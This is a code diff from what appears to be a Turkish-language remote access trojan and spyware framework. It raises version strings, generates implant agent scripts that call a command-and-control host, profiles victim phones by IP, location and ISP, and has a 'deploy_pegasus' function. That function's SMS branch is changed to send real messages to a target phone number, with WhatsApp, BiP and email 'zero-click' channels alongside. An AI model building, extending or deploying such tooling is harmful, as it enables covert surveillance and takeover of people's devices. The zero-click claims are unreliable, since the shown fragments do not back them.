@@ -140,7 +140,7 @@ def _cihaz_profil_uret(tel, ip=None, user_agent=None):
     profil = {
         "model": "Bilinmiyor", "os": "Bilinmiyor",
         "ip": ip or "", "konum": "Bilinmiyor", "isp": "Bilinmiyor",
-        "agent": "VEYAT-IMPLANT-v1.600.0",
+        "agent": "VEYAT-IMPLANT-v1.700.0",
         "tespit_kaniti": {},
     }
     # 1) Gerçek IP/geo/ISP (ipinfo.io → ip-api.com → ipwhois.io zinciri)
@@ -199,7 +199,7 @@ def haxrat_ajani_olustur(hedef_os="android", c2_host="127.0.0.1", c2_port=HAXRAT
     token = uuid.uuid4().hex[:16]
     ajani_kod = rf'''#!/usr/bin/env python3
 # -*- coding: utf-8 -*-
-# HAXRAT AJANI v1.600.0 — SQL VEYAT (Haxxus mimarisi — GERÇEK — TAM KONTROL)
+# HAXRAT AJANI v1.700.0 — SQL VEYAT (Haxxus mimarisi — GERÇEK — TAM KONTROL)
 # V1.600.0 [1.1]: HTTP protokolü (urllib) — Flask C2 ile uyumlu, istemci kütüphanesi yok
 import os, sys, json, time, shutil, subprocess, sqlite3, re, logging
 import urllib.request, urllib.error
@@ -657,7 +657,7 @@ class RATFramework:
                 "device_info": device_info,
                 "status": "ACTIVE",
                 "last_seen": datetime.now().isoformat(),
-                "agent": "VEYAT-IMPLANT-v1.600.0",
+                "agent": "VEYAT-IMPLANT-v1.700.0",
                 "c2_endpoint": f"https://{C2_TUNNEL}:{C2_PORT}/{session_id}",
                 "resume_kod": f"SQL_VEYAT_1.600.0 -r {session_id}",
             }
@@ -711,7 +711,15 @@ def deploy_pegasus(target_phone, kanal="whatsapp", ip=None, user_agent=None,
     if kanal == "whatsapp":
         kanit["whatsapp"] = _whatsapp_zero_click(target_phone)
     elif kanal == "sms":
-        kanit["sms"] = _sms_zero_click(target_phone)
+        # V1.700.0: Önce GERÇEK gönderim (termux-sms-send / Textbelt),
+        # başarısızsa SMPP PDU kanıtına düş.
+        import rat_sistemi as _rs
+        sonuc = _rs.sms_gonder(target_phone)
+        gercek = sonuc.startswith("✔")
+        kanit["sms"] = {"gercek": gercek,
+                        "aciklama": sonuc.replace("\n", " ").strip()[:200]}
+        if not gercek:
+            kanit["sms_smpp"] = _sms_zero_click(target_phone)
     elif kanal == "bip":
         kanit["bip"] = _bip_zero_click(target_phone)
     elif kanal == "email":
